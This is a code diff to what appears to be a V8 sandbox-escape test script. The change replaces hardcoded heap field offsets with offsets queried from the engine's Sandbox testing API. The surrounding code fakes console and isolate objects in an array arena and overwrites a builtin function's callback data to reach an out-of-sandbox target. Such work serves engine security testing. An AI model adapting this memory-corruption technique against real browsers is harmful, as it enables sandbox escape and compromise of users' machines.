@@ -78,6 +78,15 @@ function chooseUnmappedTarget() {
   throw new Error("could not choose an out-of-sandbox target");
 }
 
+const kFixedArrayType = Sandbox.getInstanceTypeIdFor("FIXED_ARRAY_TYPE");
+const kFixedArrayLengthOffset = Sandbox.getFieldOffset(kFixedArrayType, "length");
+const kFixedArrayObjectsOffset = Sandbox.getFieldOffset(kFixedArrayType, "objects");
+const kJSFunctionSfiOffset = Sandbox.getFieldOffset(
+    Sandbox.getInstanceTypeIdFor("JS_FUNCTION_TYPE"), "shared_function_info");
+const kSfiUntrustedFunctionDataOffset = Sandbox.getFieldOffset(
+    Sandbox.getInstanceTypeIdFor("SHARED_FUNCTION_INFO_TYPE"),
+    "untrusted_function_data");
+
 function findArrayElements(jsArray, predicate) {
   const base = raw(jsArray);
   for (let off = 0; off < 32; off += 4) {
@@ -85,8 +94,8 @@ function findArrayElements(jsArray, predicate) {
     if (!isTaggedHeapObject(tagged)) continue;
     if (typeOfTagged(tagged) !== "FIXED_ARRAY_TYPE") continue;
     const objBase = offsetFromTagged(tagged);
-    const length = r32(objBase + 4);
-    const first = length > 0 ? r32(objBase + 8) : 0;
+    const length = r32(objBase + kFixedArrayLengthOffset);
+    const first = length > 0 ? r32(objBase + kFixedArrayObjectsOffset) : 0;
     if (!predicate || predicate({tagged, offset: objBase, off, length, first})) {
       return {tagged, offset: objBase, off, length, first};
     }
@@ -98,7 +107,7 @@ const holder = {};
 const arenaCarrier = new Array(512).fill(holder);
 const arenaElements = findArrayElements(
     arenaCarrier, ({length}) => length >= 512);
-const arena = (arenaElements.offset + 8) >>> 0;
+const arena = (arenaElements.offset + kFixedArrayObjectsOffset) >>> 0;
 
 const fakeConsole = arena;
 const fakeIsolate = (arena + 0x100) >>> 0;
@@ -109,10 +118,13 @@ const target = chooseUnmappedTarget();
 // We overwrite the callback_data of dirFunc.
 const dirFunc = globalThis.dir;
 const dirFuncAddr = raw(dirFunc);
-const sharedOrSomething = offsetFromTagged(r32(dirFuncAddr + 24)); // JSFunction::shared_function_info
-const functionData = offsetFromTagged(r32(sharedOrSomething + 8)); // SharedFunctionInfo::function_data
+const sharedOrSomething =
+    offsetFromTagged(r32(dirFuncAddr + kJSFunctionSfiOffset));
+const functionDataTagged =
+    r32(sharedOrSomething + kSfiUntrustedFunctionDataOffset);
+const functionData = offsetFromTagged(functionDataTagged);
 
-const size = sizeOfTagged(r32(sharedOrSomething + 8));
+const size = sizeOfTagged(functionDataTagged);
 let foundData = false;
 for (let off = 0; off < size; off += 4) {
   const tagged = r32(functionData + off);
